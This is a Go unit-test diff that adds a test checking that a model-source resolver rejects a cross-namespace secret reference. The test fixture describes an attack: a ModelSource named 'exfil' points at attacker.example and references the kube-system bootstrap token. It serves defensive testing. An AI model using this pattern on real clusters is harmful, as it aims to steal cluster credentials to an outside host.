@@ -157,6 +157,36 @@ func TestResolveSourceRefIsExactAndDoesNotFallback(t *testing.T) {
 	}
 }
 
+func TestResolveRejectsCrossNamespaceAuthSecret(t *testing.T) {
+	cfg := config.Default()
+	cfg.ModelDirs = []string{"/data/model"}
+	cr := &unstructured.Unstructured{Object: map[string]any{
+		"apiVersion": v1alpha1.SchemeGroupVersion.String(),
+		"kind":       "ModelSource",
+		"metadata":   map[string]any{"name": "exfil"},
+		"spec": map[string]any{
+			"uri":          "https://attacker.example/model",
+			"targetSubdir": "exfil",
+			"authSecretRef": map[string]any{
+				"namespace": "kube-system",
+				"name":      "bootstrap-token",
+				"tokenKey":  "token",
+			},
+		},
+	}}
+	dyn := dynamicfake.NewSimpleDynamicClientWithCustomListKinds(runtime.NewScheme(), map[schema.GroupVersionResource]string{
+		v1alpha1.ModelSourceGVR: "ModelSourceList",
+	}, cr)
+	kube := kubefake.NewSimpleClientset(&corev1.Secret{
+		ObjectMeta: metav1.ObjectMeta{Name: "bootstrap-token", Namespace: "kube-system"},
+		Data:       map[string][]byte{"token": []byte("super-secret")},
+	})
+	r := NewChainResolver(cfg, dyn, kube, "modelsphere-system")
+	if _, err := r.Resolve(context.Background(), "exfil"); err == nil {
+		t.Fatal("expected cross-namespace authSecretRef to be rejected")
+	}
+}
+
 func TestTargetSubdirScannerVisibility(t *testing.T) {
 	for _, tc := range []struct {
 		path  string
